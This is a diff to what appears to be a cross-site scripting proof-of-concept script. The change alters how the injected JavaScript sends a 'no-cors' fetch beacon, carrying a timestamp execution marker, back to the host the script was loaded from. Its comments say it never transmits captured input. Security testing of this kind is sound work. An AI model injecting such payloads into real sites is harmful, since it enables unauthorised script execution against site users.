@@ -4,7 +4,7 @@
 // PUBLIC-SAFE: never transmits captured input; it only displays values locally.
 (function () {
   var script = document.currentScript;
-  var origin = script && script.src ? new URL(script.src).origin : location.origin;
+  var scriptUrl = script && script.src ? script.src.split('?')[0] : location.href;
   var marker = 'ARTEX_XSS_' + Date.now();
 
   // Proof that attacker-controlled JavaScript is running with access to the
@@ -57,7 +57,7 @@
 
   // Harmless execution marker; contains only a timestamp, never user input.
   try {
-    fetch(origin + '/x.js?exec=' + encodeURIComponent(marker), {
+    fetch(scriptUrl + '?exec=' + encodeURIComponent(marker), {
       mode: 'no-cors',
       cache: 'no-store'
     });
